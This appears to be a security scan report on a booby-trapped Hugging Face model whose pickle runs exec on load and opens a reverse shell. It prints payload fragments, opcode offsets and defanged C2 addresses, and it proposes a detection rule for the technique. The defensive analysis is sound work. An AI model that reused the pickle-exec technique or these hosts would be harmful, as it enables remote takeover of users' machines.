@@ -1,0 +1,57 @@
+RepoBeagle safety scan: huggingface[.]co/star23/baller13
+SUBSTITUTE candidate (not from an X post): publicly reported by JFrog (27 Feb 2024) and still live.
+Scanned: 2026-11-28 22:5x Europe/Lisbon (UTC+0). HEAD 6bffdc4427b56fbfb000476811f919289d4d31f2, 122 downloads, 2 likes, disabled=False, account star23 created 2023-12-13.
+
+================================================================================
+TOOL
+================================================================================
+Tool: RepoBeagle v1.201.0 (tag v1.201.0, commit cf86783c1b3d04e787ae0ce1a194763d1ebca8e9, pinned image ghcr.io/javierbits/repobeagle:v1.201.0)
+Updater: [redacted]/repobeagle-update.sh exit 0; releases API 403 -> git ls-remote fallback; already current (image signature verified when v1.201.0 was installed 28 Nov 2026 15:30 Europe/Lisbon).
+mode: local (no docker) -- host-tools mode, not sandboxed (Docker not installed; not installed).
+HF access: unauthenticated (HF_TOKEN/HUGGING_FACE_HUB_TOKEN/HF_HUB_TOKEN unset). Nothing executed, loaded, unpickled or imported. No archive extracted to disk.
+fetched_via: git clone --depth 1 --filter=blob:none + sparse checkout (1 archives/binaries listed, not downloaded). GIT_LFS_SKIP_SMUDGE=1.
+Tool time: 3.2s   files: 8
+Tool verdict: YELLOW
+  critical 0  high 0  medium 1  low 0
+  MEDIUM [agent-checks] pytorch_model.bin
+    "Prebuilt binary/compiled artifact (not downloaded/inspected)"
+    "Archives/binaries are never downloaded or extracted; their contents cannot be vetted."
+  Raw tool JSON: baller13.json
+  Note: v1.201.0 does not open pickles, so it only flags the binary as uninspected. The proof below is my own review.
+
+================================================================================
+FINAL VERDICT
+================================================================================
+RED -- confirmed booby trap: pytorch_model.bin is a pickle that runs builtins.exec on load and opens a reverse shell to 136.243[.]156[.]120:53252.
+Raised from the tool's YELLOW because opcode review proved intent (balanced rule: RED for a confirmed booby trap).
+
+================================================================================
+KEY FINDINGS (file + byte offset)
+================================================================================
+1) CRITICAL / booby trap -- load-time code execution in pytorch_model.bin
+   File: pytorch_model.bin (231,139 B, sha256 b36f04a774ed4f14104a053d077e029dc27cd1bf8d65a4c5dd5fa616e4ee81a4), read with one HTTP Range request (HTTP 206, whole 231 KB file).
+   Container: ZIP, 17 members. Member pytorch_standard_model/data.pkl: deflate, 2,140 B at file offset 301, 4,103 B decompressed (decompressed in memory only, never written, never unpickled).
+   Disassembled with pickletools.genops (no execution):
+     data.pkl+2     GLOBAL 'builtins exec'
+     data.pkl+18    string argument (the code that exec will run)
+     data.pkl+1030  REDUCE  -> calls exec(<string>) when torch.load() unpickles
+     data.pkl+1031  GLOBAL '__main__ TheModelClass' (decoy: the rest is a normal tiny CNN: Conv2d, MaxPool2d, Linear)
+   Payload string at data.pkl+18 (verbatim, not run):
+     RHOST="136.243[.]156[.]120";RPORT=53252;
+     from sys import platform
+     … [truncated]
+   Meaning: whoever loads this file with torch.load (transformers from_pretrained, weights_only=False) gets an interactive shell sent to 136.243[.]156[.]120:53252 on Linux/macOS and PowerShell on Windows.
+   Matches the public JFrog report (sibling of the deleted baller423/goober2, C2 210.117[.]212[.]93:4242).
+   HF page scanners (seen in search result text) mark it unsafe; the repo is nevertheless still downloadable.
+2) No other code: no .py, no config auto_map, no GGUF. Other files: .gitattributes, README.md (15 B), config.json, generation_config.json, special_tokens_map.json, tokenizer.json (1.8 MB), tokenizer.model, tokenizer_config.json.
+
+================================================================================
+RECOMMENDED ACTIONS
+================================================================================
+- Never load this file. Do not use torch.load(weights_only=False) or from_pretrained on it.
+- If it was ever loaded: treat the host as compromised and check egress logs for 136.243[.]156[.]120:53252 / 210.117[.]212[.]93:4242.
+- Report to Hugging Face and JFrog if desired (not done).
+- Check idea for javierbits/repobeagle (send to Nova): open pickle members in .bin/.pt/.pth/.ckpt/.pkl via Range + genops and flag exec/eval/os/subprocess/socket GLOBALs and REDUCE (this repo is a clean true-positive test case).
+
+CLEANUP / TIME
+  Throwaway files deleted; no temporary review files remain. Nothing executed.
